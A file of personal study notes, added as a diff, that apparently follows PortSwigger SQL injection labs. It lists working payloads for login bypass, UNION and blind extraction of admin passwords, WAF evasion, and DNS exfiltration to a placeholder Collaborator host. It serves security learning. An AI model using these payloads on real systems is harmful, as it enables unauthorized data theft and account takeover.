@@ -1,0 +1,489 @@
+SQL Injection:
+
+identify entry points. 
+put ' ==> look for errors
+look for diff in responses
+payloads with time delay
+OAST interactions
+
+Tools:
+Burp Scanner
+
+Pain points:
+WHERE clause of SELECT
+WHERE clause of UPDATE
+TABLE/COL NAME in SELECT
+ORDER BY clause of SELECT
+
+Purpose:
+get hidden data
+change app logic
+UNION attack to get data from different database table
+BLIND SQLi where results not returned in response (tricky)
+
+Get Hidden Data:
+https://insecure-website.com/products?category=Gifts
+SELECT * FROM products WHERE category = 'Gifts' AND released = 1
+
+'--
+' OR 1=1-- (unsafe)
+' AND 1=1-- aur ' AND 1=2-- (safe)
+
+Lab 1: SQL injection vulnerability in WHERE clause allowing retrieval of hidden data
+Solution: category' OR '1'='1
+
+Change App Logic:
+SELECT * FROM users WHERE username = 'wiener' AND password = 'bluecheese'
+
+'-- (become SELECT * FROM users WHERE TRUE returns 1st record in database, mostly admin)
+administrator'-- (might not work if there is no username called administrator)
+
+Lab 2: SQL injection vulnerability allowing login bypass
+Solution: '--
+
+Get Data from other database table:
+
+UNION - SELECT query:
+SELECT name, description FROM products WHERE category = 'Gifts'
+
+' UNION SELECT username,password FROM users-- (works only if we know username,password tables)
+
+Blind SQLi (tricky)
+Techniques:
+1. change logic of query and trigger difference in response
+
+Examples:
+https://example.com/products?id=10
+SELECT * FROM products WHERE id = 10;
+
+10 AND 1=1 returns TRUE and no change in output
+10 AND 1=2 displays no product ya phir product not found
+Note the difference.
+
+2. conditional trigger of database error
+
+Examples:
+CASE
+WHEN (1=something)
+THEN 1
+ELSE 1/0
+END
+
+If something is 1 then the query is true. if not it will go to else branch gives error. 
+If error is hide then observe
+
+a) difference in HTTP status
+b) difference in response content
+c) difference in connection behavior
+
+Extract Information:
+
+First confirm the users table
+' AND (SELECT 'a' FROM users LIMIT 1)='a
+
+Confirm if administrator account exist
+' AND (SELECT 'a' FROM users WHERE username='administrator')='a
+
+Determine password length
+' AND (SELECT 'a' FROM users WHERE username='administrator' AND LENGTH(password)>1)='a
+Keep changing (password)>1 to (password)>2 ...
+
+Example: Tracking Cookie:
+Cookie: TrackingId=xyz
+
+Extract individual characters
+TrackingId=xyz' AND (SELECT SUBSTRING(password,1,1) FROM users WHERE username='administrator')='a
+
+Trigger in time delay: functions are
+PostgreSQL	pg_sleep(5)
+MySQL	SLEEP(5)
+Microsoft SQL Server	WAITFOR DELAY '0:0:5'
+Oracle	DBMS_PIPE.RECEIVE_MESSAGE('a',5)
+
+Examples:
+Cookie: TrackingId=abc123
+
+Confirm Injection Point
+TrackingId=x'||pg_sleep(10)--
+
+Establish true/false signals
+Cookie: TrackingId=x';SELECT CASE WHEN (1=1) THEN pg_sleep(10) ELSE pg_sleep(0) END-- (true)
+Cookie: TrackingId=x';SELECT CASE WHEN (1=2) THEN pg_sleep(10) ELSE pg_sleep(0) END-- (false)
+
+Check if users table exists:
+Cookie: TrackingId=x';SELECT CASE WHEN (EXISTS(SELECT 1 FROM information_schema.tables WHERE table_name='users')) THEN pg_sleep(5) ELSE pg_sleep(0) END--
+
+Check if administrator exists:
+Cookie: TrackingId=x';SELECT CASE WHEN (username='administrator') THEN pg_sleep(10) ELSE pg_sleep(0) END FROM users--
+
+Extract password length:
+Cookie: TrackingId=x';SELECT CASE WHEN (username='administrator' AND LENGTH(password)>1) THEN pg_sleep(10) ELSE pg_sleep(0) END FROM users--
+
+Extract individual characters:
+Cookie: TrackingId=x';SELECT CASE WHEN (username='administrator' AND SUBSTRING(password,1,1)='a') THEN pg_sleep(10) ELSE pg_sleep(0) END FROM users--
+
+Then move to position 2: SUBSTRING(password,2,1)='a' and so on...
+
+OAST is especially important because the database can execute asynchronously:
+the HTTP response may look completely normal, and timing tests may reveal nothing.
+
+1. inject SQL 
+2. make the server perform DNS/HTTP interactions
+3. observe in burp collaborator
+4. optional place database output inside the requested hostname
+
+SQL injection: trigger an OAST interaction:
+The first PortSwigger lab uses an Oracle database, not PostgreSQL.
+Replace COLLABORATOR-DOMAIN with your generated Collaborator hostname.
+
+TrackingId=x' UNION SELECT EXTRACTVALUE(
+	xmltype('<?xml version="1.0" encoding="UTF-8"?>
+	<!DOCTYPE root [
+		<!ENTITY % remote SYSTEM "http://COLLABORATOR-DOMAIN/">
+		%remote;
+	]>'),
+	'/l'
+) FROM dual--
+
+SQL injection: exfiltrate database data through DNS
+TrackingId=x' UNION SELECT EXTRACTVALUE(
+	xmltype('<?xml version="1.0" encoding="UTF-8"?>
+	<!DOCTYPE root [
+		<!ENTITY % remote SYSTEM "http://'||(
+			SELECT password FROM users WHERE username='administrator'
+		)||'.COLLABORATOR-DOMAIN/">
+		%remote;
+	]>'),
+	'/l'
+) FROM dual--
+
+Database-specific OAST mechanisms
+
+Refer PortSwigger's SQLi cheat sheet
+
+Second Order SQLi AKA Stored SQLi:
+First order: user input from HTTP request -> SQL query (unsafe)
+Second order: user input from HTTP request -> STORE it for FUTURE-USE. retrieval in unsafe way
+
+Check database / platform:
+what is syntax, string concatenation
+how to comments => In MySQL we need space after --. Alternatively we can also use # for comments. Check SQLi Cheetsheet for DB specific syntax.
+how to batch or stack queries
+what is platform specific API
+what error messages
+
+1. Identify the SQLi vulnerability is there or not
+2. Get info about database
+3. choose different payload test for different database type (check cheatsheet)
+
+Query Database Type and Version:
+1. Identify type and version of database software
+2. Identify tables and columns in database
+
+1. Query TYPE and VERSION of database
+Database type			Query
+Microsoft, MySQL		SELECT @@version
+Oracle					SELECT banner FROM v$version
+						SELECT version FROM v$instance
+PostgreSQL				SELECT version()
+
+Microsoft SQL server @@version is a global variable, MySQL @@version is a system variable, Oracle v$version is a dynamic performance viewer and banner is a column, PostgreSQL version() is a builtin function
+
+Examples:
+' UNION SELECT @@version--
+
+Use version specific syntaxes:
+PostgreSQL, MySQL, Microsoft SQL, MariaDB: SELECT * FROM information_schema.tables
+(check cheetsheet)
+
+SQLi in different Contexts:
+Input: JSON / XML format
+Advantage to attacker: Obfuscate characters (legal w.r.t other formats) and Bypass WAF that detect standard SQLi in payload
+
+Examples:
+Encode 's' character:
+<stockCheck>
+<productId>123</productId>
+<storeId>999 &#x53;ELECT * FROM information_schema.tables</storeId>
+</stockCheck>
+
+Methodology: (tricky)
+
+Check mathematical expression evaluated or not
+This will help us to identify if the id is a string or int
+
+Example: 1+1 in productId
+If evalutes to 2, then don't put '
+
+Then check 1 OR 1=1-- 
+If there are two placeholders check behavior in both. Not just one.
+
+Now check for number of columns. Use ORDER BY 1-- then ORDER BY 2--
+If ORDER BY 1-- itself doesn't evaluate in one placeholder and accept in other, use other placeholder.
+
+If confirmed one column, use concatentation to extract multiple column values:
+1 UNION SELECT username || '~' || password FROM users-- 
+
+Note: use one space character after -- comments. In MySQL no space after -- is NOT a comment.
+
+How to prevent SQLi
+Use parameterized queries called Prepared statements.
+parameterized queries cannot be used in table/column names or ORDER BY clause
+
+Pro Tip: Always assume QUERY is UNSAFE and NEVER CONCATENATE the QUERY 
+
+Find SQLi using Burp Scanner: https://portswigger.net/burp/vulnerability-scanner
+
+Lab 3: SQL injection attack, querying the database type and version on Oracle
+Solution:
+1. identify the injectable point using ' => 500 internal server error
+2. perform a safe ' AND '1'='1  aur ' AND '1'='2 injection. Variation: 1=1-- and 1=2--.
+	You can also go with ' OR injection but it may be dangerous. 
+3. Find the number of columns using ORDER BY 1-- ORDER BY 2--. This will give full clarity on the number of columns which will prevent confusion in UNION SELECT attack
+	We will use UNION SELECT attack to narrow down database type, not to find the number of columns
+4. Find if the database is oracle or non-oracle using ' UNION SELECT null,null-- . If error, try ' UNION SELECT null,null FROM dual-- (provided that step 3 we got 2 cols)
+5. Try the cheatsheet SELECT queries to find the database version
+
+Lab 4: Lab: SQL injection attack, querying the database type and version on MySQL and Microsoft
+Solution: Same solution Methodology Lab 3 just SELECT @@version
+
+Listing Contents of Database
+Information schema (is a set of views): Database types EXCEPT Oracle have it
+Views = Virtual Tables
+Metadata: database names, table names (information_schema.tables), column names(information_schema.columns), data types, constraints
+The Information Schema is a standardized collection of views that exposes this metadata.
+
+A view behaves like a table when queried, but it presents information obtained from underlying database metadata.
+1. SELECT table_name FROM information_schema.tables;
+2. SELECT column_name FROM information_schema.columns WHERE table_name = 'users';
+3. SELECT username_xyzqew, password_wefsef, FROM users--
+
+Oracle doesn't implement the standard INFORMATION_SCHEMA collection. Instead, it provides its own data dictionary views, such as: USER_TABLES, ALL_TABLES, DBA_TABLES, USER_TAB_COLUMNS
+
+SELECT * FROM information_schema.tables
+TABLE_CATALOG  TABLE_SCHEMA  TABLE_NAME  TABLE_TYPE
+MyDatabase     dbo           Products    BASE TABLE
+MyDatabase     dbo           Users       BASE TABLE
+
+So basically only table_name is useful
+
+SELECT * FROM information_schema.columns WHERE table_name = 'Users'
+TABLE_CATALOG  TABLE_SCHEMA  TABLE_NAME  COLUMN_NAME  DATA_TYPE
+MyDatabase     dbo           Users       UserId       int
+MyDatabase     dbo           Users       Username     varchar
+
+Column name and data type seem useful
+
+Lab 5: SQL injection attack, listing the database contents on non-Oracle databases
+Solution:
+1. Same as Lab 3 Methodology
+2. Then follow 
+SELECT table_name FROM information_schema.tables;
+SELECT column_name FROM information_schema.columns WHERE table_name = 'users';
+SELECT username_xyzqew, password_wefsef, FROM users--
+
+Listing Contents of Oracle Database:
+1. List tables with all_tables: SELECT table_name FROM all_tables
+2. List columns with all_tab_columns: SELECT column_name FROM all_tab_columns WHERE table_name = 'USERS'
+
+Lab 6: SQL injection attack, listing the database contents on Oracle
+Solution: Same methodology as Lab 5
+
+SQL Injection UNION Attacks
+How many columns are being returned from the original query.
+Which columns returned from the original query are of a suitable data type to hold the results from the injected query
+
+1. For number of columns: two ways:
+' ORDER BY 1--
+' ORDER BY 2--
+
+' UNION SELECT NULL--
+' UNION SELECT NULL,NULL--
+We don't know datatype of column so we use NULL
+
+Difference in Techniques:
+1. ORDER BY technique: 
+Application might return database error in HTTP response
+May return generic error
+No results
+
+2. UNION SELECT NULL technique:
+if number of nulls = number of columns ===> database returns additional row in result set containing null values in each column
+
+Effect of NULL values
+1. Additional response like extra row in HTML table2
+2. Null values can trigger NullPointerException
+3. worst case => response might look like same response caused by incorrect number of nulls
+
+Lab 7: SQL injection UNION attack, determining the number of columns returned by the query
+Solution: 1st order by, then UNION SELECT NULL attack (to ensure correct database type)
+
+Finding Columns with a useful datatype:
+1. First confirm the number of columns with ORDER BY and then ensure it with UNION SELECT NULL
+2. Probe each of the NULL columns with a random string like 'a' to find out which column has the varchar datatype. 
+(this is because interesting data is normally in string form)
+3. Note the database error for additional details about datatype of a particular column:
+Example: SQL injection UNION attack, determining the number of columns returned by the query
+
+So for testing the datatype, we can use 'a' or some integer like 1 in the columns
+If we want to get the integer column as a VARCHAR we can CAST(id as VARCHAR)
+
+Lab 8: SQL injection UNION attack, finding a column containing text
+Solution: 
+1. Find the injection point with '. I tried the My Account page before trying categories. Make sure to test properly and completely
+2. Find if Boolean based injection is Allowed with AND '1'='1 and AND '1'='2 payloads
+3. Use ORDER BY 1-- ORDER BY 2-- to find the number of columns
+4. now perform UNION SELECT null, null, null-- and ensure the database is oracle or non-oracle. If is is oracle we need to use FROM DUAL
+5. Now test each of the columns with 'a' to find which column accepts VARCHAR
+6. perform the necessary commands and extractions from that/those columns only (You can use string concatenation like this: usename || '~' || passwd )
+
+Using a SQL injection UNION attack to retrieve interesting data:
+Lab 9: SQL injection UNION attack, retrieving data from other tables
+Solution: Same methodology like previous labs
+
+Lab 10: SQL injection UNION attack, retrieving multiple values in a single column
+Solution: Same methodology like previous labs
+
+Blind SQLi:
+Occurs when app vulnerable to SQLi but HTTP responses do not contain the results of the relavent SQL query OR no database errors are shown
+Many techniques LIKE UNION ATTACKS are not effective with BLIND SQLI because these attacks RELY ON RESULTS TO BE "SHOWN"
+
+Exploiting blind SQL injection by triggering conditional responses:
+1. Here IMPORTANT TO NOTE: WE ARE TESTING ON TRACKING COOKIES!!
+2. DO NOT FORGET TO LOOK FOR AND TEST THE TRACKING COOKIES!!
+Tracking Cookie Format and SQL query:
+Cookie: TrackingId=u5YD3PapBcR4lN3e7Tj4
+SELECT TrackingId FROM TrackedUsers WHERE TrackingId = 'u5YD3PapBcR4lN3e7Tj4'
+
+…xyz' AND '1'='1 : Condition is true and MESSAGE IS VISIBLE
+…xyz' AND '1'='2 : Condition is false and MESSAGE IS GONE!!
+This means that the differences in the responses of "BOOLEAN SQLi" is VISIBLE/OBSERVABLE. We need to exploit this!!
+
+Example: Assume that users table exists. Use AND and SUBSTRING(string, start, end) function.
+
+The SUBSTRING function is called SUBSTR on some types of database. For more details, see the SQL injection cheat sheet.
+
+Methodology (CONDITIONAL RESPONSES):
+TrackingId=xyz
+TrackingId=xyz' AND '1'='1
+TrackingId=xyz' AND '1'='2
+(SEND "RESPONSES" TO COMPARER)
+TrackingId=xyz' AND (SELECT 'a' FROM users LIMIT 1)='a
+TrackingId=xyz' AND (SELECT 'a' FROM users WHERE username='administrator')='a
+TrackingId=xyz' AND (SELECT 'a' FROM users WHERE username='administrator' AND LENGTH(password)>1)='a
+TrackingId=xyz' AND (SELECT 'a' FROM users WHERE username='administrator' AND LENGTH(password)>2)='a
+TrackingId=xyz' AND (SELECT 'a' FROM users WHERE username='administrator' AND LENGTH(password)>2)='a
+AND SO ON...
+After determining the length of the password, the next step is to test the character at each position to determine its value. 
+TrackingId=xyz' AND (SELECT SUBSTRING(password,1,1) FROM users WHERE username='administrator')='§a§
+
+Lab 11: Blind SQL injection with conditional responses
+Solution: Methodology just as shown as above
+
+For more advanced users, the solution described here could be made more elegant in various ways.
+For example, instead of iterating over every character, you could perform a binary search of the character space.
+Or you could create a single Intruder attack with two payload positions and the cluster bomb attack type, and work through all permutations of offsets and character values.
+
+Error Based SQLi:
+Use error messages to extract sensitive data from the database. (even in BLIND SQLI)
+1. CONDITIONAL ERROR RESPONSES 
+TRUE "CONDITION" => ERROR
+FALSE "CONDITION"" => NO ERROR
+
+2. convert BLIND SQLI to VISIBLE WITH HELP OF ERRORS 
+Example: An error might contain the actual result of an injected query, such as a username or password.
+
+Exploiting blind SQL injection by triggering conditional errors:
+This is very tricky
+1. We find the injectable point with ' leading to internal server error (in this case the tracking cookie id)
+2. We perform boolean based AND injection for both true '1'='1 and false '1'='2 cases
+3. Note if the response in both cases in step 2 is the same
+4. We need to check for confirmation of syntax error. Close the single quote xyz' with xyz'' and observe that the error goes.
+THIS MEANS THAT WE ARE NOT FINDING THE ERROR WITH BOOLEAN BASED METHOD (AND '1'='1 .. AND '1'='2) 
+BUT WE ARE FINDING ERROR WITH UNCLOSED QUOTATION MARK SYNTAX ERROR
+THIS IS GIVING US DETECTABLE DIFFERENCE IN RESPONSES. SO WE MUST EXPLOIT ACCORDING TO THIS WAY ONLY
+5. TrackingId=xyz'||(SELECT '')||' (|| is used to concatenation)
+IF THIS GIVES ERROR, THEN DATABASE TYPE MAY BE ISSUE. TRY DUAL (ORACLE)
+6. TrackingId=xyz'||(SELECT '' FROM dual)||'
+CONFIRM TABLE
+7. TrackingId=xyz'||(SELECT '' FROM not-a-real-table)||'
+VERIFY USERS TABLE EXISTS
+8. TrackingId=xyz'||(SELECT '' FROM users WHERE ROWNUM = 1)||'
+NO ERROR MEANS TABLE EXISTS
+9. You can also exploit this behavior to test conditions. 
+TrackingId=xyz'||(SELECT CASE WHEN (1=1) THEN TO_CHAR(1/0) ELSE '' END FROM dual)||' 		(error is there!!!)
+TrackingId=xyz'||(SELECT CASE WHEN (1=2) THEN TO_CHAR(1/0) ELSE '' END FROM dual)||'		(error is gone!!!)
+10. Confirm admin user
+TrackingId=xyz'||(SELECT CASE WHEN (1=1) THEN TO_CHAR(1/0) ELSE '' END FROM users WHERE username='administrator')||'
+11. Confirm password length:
+TrackingId=xyz'||(SELECT CASE WHEN LENGTH(password)>1 THEN to_char(1/0) ELSE '' END FROM users WHERE username='administrator')||'
+TrackingId=xyz'||(SELECT CASE WHEN LENGTH(password)>2 THEN to_char(1/0) ELSE '' END FROM users WHERE username='administrator')||'
+AND SO ON...
+12. TrackingId=xyz'||(SELECT CASE WHEN SUBSTR(password,1,1)='§a§' THEN TO_CHAR(1/0) ELSE '' END FROM users WHERE username='administrator')||'
+SO THIS MEANS WE GET CORRECT CHARACTER WHEN THERE IS A UNHANDLED ERROR OCCURS!!
+FILTER ALL 500 STATUS CODES
+WE CAN THEN RUN IT FOR OTHER POSITIONS
+13. TrackingId=xyz'||(SELECT CASE WHEN SUBSTR(password,1,1)='§a§' THEN TO_CHAR(1/0) ELSE '' END FROM users WHERE username='administrator')||'
+THINK IF WE CAN RUN A CLUSTER BOMB ATTACK ON THIS ONE!!
+
+
+
+
+
+
+GOAL: EXPLOIT VISIBILITY OF UNHANDLED ERRORS like 1/0 AND MAKE QUERIES THAT GIVE US CONDITIONAL ERROR RESPONSES
+
+xyz' AND (SELECT CASE WHEN (1=2) THEN 1/0 ELSE 'a' END)='a
+xyz' AND (SELECT CASE WHEN (1=1) THEN 1/0 ELSE 'a' END)='a
+
+xyz' AND (SELECT CASE WHEN (Username = 'Administrator' AND SUBSTRING(Password, 1, 1) > 'm') THEN 1/0 ELSE 'a' END FROM Users)='a
+(CHECK SQLI CHEETSHEET: There are different ways of triggering conditional errors, and different techniques work best on different database types. For more details, see the SQL injection cheat sheet.)
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+	
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
